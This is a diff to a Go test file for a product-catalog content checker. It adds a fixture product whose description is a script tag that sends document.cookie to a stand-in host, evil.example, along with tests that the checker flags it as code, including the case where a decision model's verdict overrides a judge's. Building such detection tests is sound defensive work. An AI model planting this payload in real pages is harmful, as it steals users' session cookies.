@@ -27,6 +27,9 @@ var contentCatalog = `{
     {"id": "weed", "descriptor": {"name": "Ganja kering 10 gr", "shortDesc": "Dried leaves",
       "mediaFile": [{"uri": "https://img.example.com/blurry.jpg"}]},
      "resourceAttributes": {` + resourceAttrs + `}},
+    {"id": "xss", "descriptor": {"name": "Kaos Polos Hitam", "shortDesc": "<script>fetch('//evil.example/c?'+document.cookie)</script>",
+      "mediaFile": [{"uri": "https://img.example.com/coffee.jpg"}]},
+     "resourceAttributes": {` + resourceAttrs + `}},
     {"id": "beer", "descriptor": {"name": "Bintang Beer 330ml", "shortDesc": "Cold beer",
       "mediaFile": [{"uri": "https://img.example.com/tiny.jpg"}]},
      "resourceAttributes": {` + resourceAttrs + `, "physical": {"weight": {"unitCode": "ML", "unitQuantity": 330}}}},
@@ -60,7 +63,11 @@ var contentFacts = map[string]any{
 	"judge": map[string]any{
 		"phone": map[string]any{"imageChecked": true, "imageMatchesProduct": false, "imageReason": "The image shows an iPhone.",
 			"contradictions": []any{map[string]any{"property": "storage", "specifications": "64GB", "description": "128GB"}}, "legalConcern": ""},
-		"coffee-again": map[string]any{"imageChecked": true, "imageMatchesProduct": true, "imageReason": "Coffee beans.", "contradictions": []any{}, "legalConcern": ""},
+		"coffee-again": map[string]any{"imageChecked": true, "imageMatchesProduct": true, "imageReason": "Coffee beans.", "contradictions": []any{}, "legalConcern": "",
+			"codeCheck": map[string]any{"classification": "NORMAL", "detectedType": "None", "severity": "LOW", "confidence": 0.97, "reason": "Ordinary product text.", "evidence": []any{}}},
+		"xss": map[string]any{"imageChecked": true, "imageMatchesProduct": true, "imageReason": "Coffee beans.", "contradictions": []any{}, "legalConcern": "",
+			"codeCheck": map[string]any{"classification": "CODE_OR_SCRIPT", "detectedType": "JavaScript", "severity": "CRITICAL", "confidence": 0.99,
+				"reason": "The short description is a script tag that sends the cookie to another site.", "evidence": []any{"<script>fetch(...document.cookie)</script>"}}},
 	},
 }
 
@@ -88,6 +95,7 @@ func TestContentChecks(t *testing.T) {
 		"beer":         {"PRODUCT_RESTRICTED_NOT_AGE_GATED"},
 		"coffee":       {"DUPLICATE_PRODUCT", "DUPLICATE_RESOURCE_ID"},
 		"coffee-again": {"DUPLICATE_PRODUCT"},
+		"xss":          {"TEXT_CODE_OR_SCRIPT", "TEXT_EXCESSIVE_SPECIAL_CHARACTERS"},
 	}
 	if !reflect.DeepEqual(got, want) {
 		t.Errorf("content findings\n got %v\nwant %v", got, want)
@@ -101,10 +109,16 @@ func TestContentChecks(t *testing.T) {
 		}
 	}
 
+	for _, f := range r.Findings {
+		if f.Code == "TEXT_CODE_OR_SCRIPT" && f.Detail != "CODE_OR_SCRIPT (JavaScript, severity CRITICAL): The short description is a script tag that sends the cookie to another site." {
+			t.Errorf("TEXT_CODE_OR_SCRIPT detail = %q", f.Detail)
+		}
+	}
+
 	// Products without a verdict have the judge checks reported as not
 	// run, not as passed.
 	for _, it := range r.Items {
-		if it.ItemID == "weed" && !reflect.DeepEqual(it.NotRun, []string{"IMAGE_PRODUCT_MISMATCH", "PRODUCT_LEGALITY_CONCERN", "SPEC_DESCRIPTION_CONFLICT"}) {
+		if it.ItemID == "weed" && !reflect.DeepEqual(it.NotRun, []string{"IMAGE_PRODUCT_MISMATCH", "PRODUCT_LEGALITY_CONCERN", "SPEC_DESCRIPTION_CONFLICT", "TEXT_CODE_OR_SCRIPT"}) {
 			t.Errorf("weed notRun = %v", it.NotRun)
 		}
 		if it.ItemID == "phone" && len(it.NotRun) != 0 {
@@ -127,8 +141,8 @@ func TestContentChecksWithoutFacts(t *testing.T) {
 		t.Errorf("score = %d, want 100: %+v", r.Score, r.Findings)
 	}
 	for _, it := range r.Items {
-		if it.ItemType == "resource" && len(it.NotRun) != 6 {
-			t.Errorf("resource notRun = %v, want the 3 image checks and the 3 judge checks", it.NotRun)
+		if it.ItemType == "resource" && len(it.NotRun) != 7 {
+			t.Errorf("resource notRun = %v, want the 3 image checks and the 4 judge checks", it.NotRun)
 		}
 	}
 }
@@ -148,6 +162,72 @@ func sortStrings(s []string) {
 	for i := 1; i < len(s); i++ {
 		for j := i; j > 0 && s[j] < s[j-1]; j-- {
 			s[j], s[j-1] = s[j-1], s[j]
+		}
+	}
+}
+
+// The decision model's answer (facts.code) is what the code check
+// reports when present, in place of the judge's codeCheck, and it runs
+// the check even for products the judge did not see.
+func TestCodeCheckFromDecisionModel(t *testing.T) {
+	a := newAssessor(t)
+	var in map[string]any
+	if err := json.Unmarshal([]byte(contentCatalog), &in); err != nil {
+		t.Fatal(err)
+	}
+	facts := map[string]any{
+		"capabilities": map[string]any{"media": false, "judge": false, "code": true},
+		"code": map[string]any{
+			// The judge would say CODE_OR_SCRIPT for xss; without judge
+			// facts here, only the decision model decides.
+			"xss":   map[string]any{"classification": "CODE_OR_SCRIPT", "detectedType": "JavaScript", "severity": "HIGH", "confidence": 0.97, "reason": "Decision model: 97% likely code.", "evidence": []any{"<sc"}},
+			"weed":  map[string]any{"classification": "SUSPICIOUS", "detectedType": "Suspicious pattern", "severity": "MEDIUM", "confidence": 0.4, "reason": "Needs review.", "evidence": []any{}},
+			"phone": map[string]any{"classification": "NORMAL", "detectedType": "None", "severity": "LOW", "confidence": 0.99, "reason": "Ordinary text.", "evidence": []any{}},
+		},
+	}
+	r, err := a.Assess(context.Background(), in, facts, time.Now())
+	if err != nil {
+		t.Fatal(err)
+	}
+	details := map[string]string{}
+	for _, f := range r.Findings {
+		if f.Code == "TEXT_CODE_OR_SCRIPT" {
+			details[f.ItemID] = f.Detail
+		}
+	}
+	want := map[string]string{
+		"xss":  "CODE_OR_SCRIPT (JavaScript, severity HIGH): Decision model: 97% likely code.",
+		"weed": "SUSPICIOUS (Suspicious pattern, severity MEDIUM): Needs review.",
+	}
+	if !reflect.DeepEqual(details, want) {
+		t.Errorf("TEXT_CODE_OR_SCRIPT findings\n got %v\nwant %v", details, want)
+	}
+	for _, it := range r.Items {
+		has := false
+		for _, c := range it.NotRun {
+			has = has || c == "TEXT_CODE_OR_SCRIPT"
+		}
+		_, answered := facts["code"].(map[string]any)[it.ItemID]
+		if it.ItemType == "resource" && has == answered {
+			t.Errorf("%s: TEXT_CODE_OR_SCRIPT in notRun = %v, but the decision model answered = %v", it.ItemID, has, answered)
+		}
+	}
+
+	// With both, the decision model wins over the judge's codeCheck.
+	both := map[string]any{
+		"capabilities": map[string]any{"judge": true, "code": true},
+		"judge":        contentFacts["judge"],
+		"code": map[string]any{
+			"xss": map[string]any{"classification": "NORMAL", "detectedType": "None", "severity": "LOW", "confidence": 0.9, "reason": "", "evidence": []any{}},
+		},
+	}
+	r, err = a.Assess(context.Background(), in, both, time.Now())
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, f := range r.Findings {
+		if f.Code == "TEXT_CODE_OR_SCRIPT" && f.ItemID == "xss" {
+			t.Errorf("judge's codeCheck used although the decision model answered NORMAL: %q", f.Detail)
 		}
 	}
 }
